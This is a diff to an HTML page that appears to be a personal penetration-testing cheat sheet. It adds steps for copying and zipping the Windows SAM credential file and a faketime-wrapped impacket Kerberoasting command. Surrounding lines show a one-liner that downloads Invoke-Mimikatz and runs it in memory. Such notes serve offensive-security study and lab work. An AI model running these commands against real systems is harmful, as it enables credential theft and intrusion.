@@ -341,9 +341,20 @@ scp bob@192.168.49.128:/home/user/myfile myfile  #download</code></pre>
                  <p>Run it directly in memory</p>
                  <pre><code class="language-powershell">IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/EmpireProject/Empire/master/data/module_source/credentials/Invoke-Mimikatz.ps1')</code></pre>
                  <p>Using IWR</p>
-                 <pre><code class="language-powershell">iwr -uri http://192.168.48.3/PowerUp.ps1 -Outfile PowerUp.ps1</code></pre>
-                   
+                 <pre><code class="language-powershell">iwr -uri http://192.168.48.3/PowerUp.ps1 -Outfile PowerUp.ps1</code></pre>   
                 </ul>
+
+                <h2>Compressing files</h2>
+                <ul>
+                    <h3>Windows</h3>
+                    <ul>
+                <pre><code class="language-powershell">Copy-Item C:\windows.old\Windows\System32\SAM C:\Users\celia.almeda\documents\SAM  #Copy the file in another directory
+Compress-Archive -Path C:\Users\celia.almeda\documents\SAM -DestinationPath C:\Users\celia.almeda\documents\sam.zip  #Convert it to zip
+#Now attempt to download it with any other tool</code></pre>  
+                </ul>
+                </ul>
+
+
             </div>    
 
             <div class="notion-header"> 
@@ -363,6 +374,10 @@ scp bob@192.168.49.128:/home/user/myfile myfile  #download</code></pre>
                     <p>In case it still fails try the following</p>
                     <pre><code class="language-bash">sudo systemctl stop systemd-timesyncd
 sudo ntpdate 10.129.232.88</code></pre>
+                    <p>If this command fails or drops your ligolo agent try using this one</p>
+                    <pre><code class="language-bash">faketime "$(ntpdate -q 192.168.178.172 | cut -d ' ' -f 1,2)" impacket-GetUserSPNs -request -dc-ip 192.168.178.172 'laser.com/yulia.weber'    
+#faketime "$(ntpdate -q TARGET_ADRESS | cut -d ' ' -f 1,2)" COMMAND_YOU_WOULD_LIKE_TO_EXECUTE</code></pre>
+                    
                 </ul>
             </div>
 
